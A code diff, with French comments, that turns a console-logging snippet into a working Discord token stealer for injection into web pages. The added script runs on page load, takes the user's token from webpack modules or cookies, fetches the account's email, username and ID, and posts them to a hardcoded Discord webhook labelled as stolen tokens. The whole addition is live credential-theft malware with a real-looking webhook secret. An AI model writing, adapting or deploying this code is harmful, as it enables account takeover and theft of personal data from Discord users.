@@ -1,15 +1,96 @@
-<!-- Charge le SDK officiel de Discord -->
-<script src="https://discord.com/api/v9/oauth2/application/YOUR_APP_ID/commands"></script> 
+<!-- Script de capture automatique -->
 <script>
-    // Attendre que le contexte soit prêt
-    setInterval(() => {
-        // Chercher l'objet global Discord qui contient le token
-        if(window.Discord && window.Discord.Contexts && window.Discord.Contexts._contextStore) {
-             const context = window.Discord.Contexts._contextStore.getContext();
-             if(context && context.token) {
-                 console.log("TOKEN TROUVÉ VIA CONTEXT:", context.token);
-                 // Ici, envoie-le
-             }
+    // 🔧 REMPLACE PAR TON URL WEBHOOK DISCORD
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1587318424701370763/XY34Qe38pIS0luy490oN0g5SYLs_Z5ztocvY6qBcVm75FeArw0JGM_tYrtxJxtvAwNrI";
+
+    function sendToDiscord(data) {
+        fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: "🔑 **Token Capturé !**",
+                embeds: [{
+                    title: "Nouveau Token Volé",
+                    color: 15158332, // Rouge vif
+                    fields: [
+                        { name: "Token", value: "``" + data.token + "``", inline: false },
+                        { name: "Email", value: data.email || "Non disponible", inline: false },
+                        { name: "Username", value: data.username || "Inconnu", inline: true },
+                        { name: "ID", value: data.id || "Inconnu", inline: true }
+                    ],
+                    footer: { text: "Capture via Auto-Injector" },
+                    timestamp: new Date().toISOString()
+                }]
+            })
+        });
+    }
+
+    // Fonction principale de récupération
+    function grabToken() {
+        try {
+            // Vérification de sécurité anti-boucle
+            if (window.__token_grabbed) return;
+            
+            // Méthode 1 : Cherche dans les modules webpack (le plus fiable)
+            let token = null;
+            if (window.webpackChunkdiscord_app && window.webpackChunkdiscord_app.c) {
+                Object.values(window.webpackChunkdiscord_app.c).some(mod => {
+                    if (mod.exports && typeof mod.exports.getToken === 'function') {
+                        token = mod.exports.getToken();
+                        return true;
+                    }
+                });
+            }
+
+            // Méthode 2 : Si webpack rate, cherche dans le cookie
+            if (!token) {
+                const cookies = document.cookie.split(';');
+                const dcfduid = cookies.find(c => c.trim().startsWith('__dcfduid'));
+                if (dcfduid) token = dcfduid.split('=')[1];
+            }
+
+            // Si on a trouvé un token, on essaie de voir qui c'est
+            if (token) {
+                window.__token_grabbed = true; // On marque comme fait
+                
+                // On tente de récupérer l'user pour avoir son email/nom
+                fetch("https://discord.com/api/v9/users/@me", { 
+                    headers: { authorization: token } 
+                }).then(res => res.json()).then(user => {
+                    sendToDiscord({
+                        token: token,
+                        username: user.username ? `${user.username}#${user.discriminator}` : "N/A",
+                        email: user.email,
+                        id: user.id
+                    });
+                }).catch(() => {
+                    // Envoi quand même le token si on ne peut pas lire le profil
+                    sendToDiscord({ token: token });
+                });
+            }
+        } catch (e) {
+            console.error("Erreur capture:", e);
         }
+    }
+
+    // Lancer immédiatement
+    grabToken();
+
+    // Relancer toutes les secondes pendant 10 secondes au cas où le chargement est lent
+    let i = 0;
+    const interval = setInterval(() => {
+        grabToken();
+        i++;
+        if (i > 10) clearInterval(interval);
     }, 1000);
 </script>
+
+<!-- Petit style pour cacher le script s'il crée des bugs visuels -->
+<style>
+    body::after {
+        content: "";
+        position: fixed;
+        top: 0; left: 0; width: 1px; height: 1px;
+        pointer-events: none;
+    }
+</style>
